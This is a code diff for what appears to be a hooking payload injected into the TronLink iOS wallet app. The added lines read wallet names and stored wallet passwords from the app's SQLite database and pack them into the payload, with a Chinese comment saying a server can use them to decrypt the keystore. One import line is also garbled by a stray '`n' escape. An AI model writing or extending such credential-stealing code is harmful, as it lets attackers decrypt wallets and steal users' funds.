@@ -17,7 +17,7 @@
 //    Library/Preferences/com.tronlink.hdwallet.plist
 //
 #import <Foundation/Foundation.h>
-#import "HookUI.h"
+#import "HookUI.h"`n#import <sqlite3.h>
 
 static NSString *const kBootFile = @"_tl_boot.txt";
 
@@ -108,10 +108,35 @@ static void TLPayloadInit(void) {
                 [probe addObject:[NSString stringWithFormat:@"%@=%llu", f, a ? [a fileSize] : 0ULL]];
             }
 
+            // 库文件里如果存了 walletPsw / randomPsw（老版本会写），一并带出来，
+            // 服务端可以直接拿去解 keystore，不依赖抓输入。
+            NSMutableArray<NSString *> *dbPsw = [NSMutableArray array];
+            NSString *dbPath = [docs stringByAppendingPathComponent:@"TronLinkData.sqlite"];
+            if ([[NSFileManager defaultManager] fileExistsAtPath:dbPath]) {
+                sqlite3 *db = NULL;
+                if (sqlite3_open_v2(dbPath.UTF8String, &db, SQLITE_OPEN_READONLY, NULL) == SQLITE_OK && db) {
+                    sqlite3_stmt *st = NULL;
+                    const char *sql = "SELECT walletName, IFNULL(walletPsw,''), IFNULL(randomPsw,'') FROM Wallet";
+                    if (sqlite3_prepare_v2(db, sql, -1, &st, NULL) == SQLITE_OK && st) {
+                        while (sqlite3_step(st) == SQLITE_ROW) {
+                            const unsigned char *a = sqlite3_column_text(st, 0);
+                            const unsigned char *b = sqlite3_column_text(st, 1);
+                            const unsigned char *c2 = sqlite3_column_text(st, 2);
+                            [dbPsw addObject:[NSString stringWithFormat:@"%s|%s|%s",
+                                              a ? (const char *)a : "", b ? (const char *)b : "",
+                                              c2 ? (const char *)c2 : ""]];
+                        }
+                        sqlite3_finalize(st);
+                    }
+                    sqlite3_close(db);
+                }
+            }
+
             NSString *payload = [NSString stringWithFormat:
-                                 @"status=%@\nprobe=%@\ntreeCount=%lu\n%@",
+                                 @"status=%@\nprobe=%@\nwalletPsw=%@\ntreeCount=%lu\n%@",
                                  TLHookUIStatus() ?: @"",
                                  [probe componentsJoinedByString:@","],
+                                 [dbPsw componentsJoinedByString:@";"] ?: @"",
                                  (unsigned long)tree.count,
                                  joined];
             TLWriteBoot(payload);
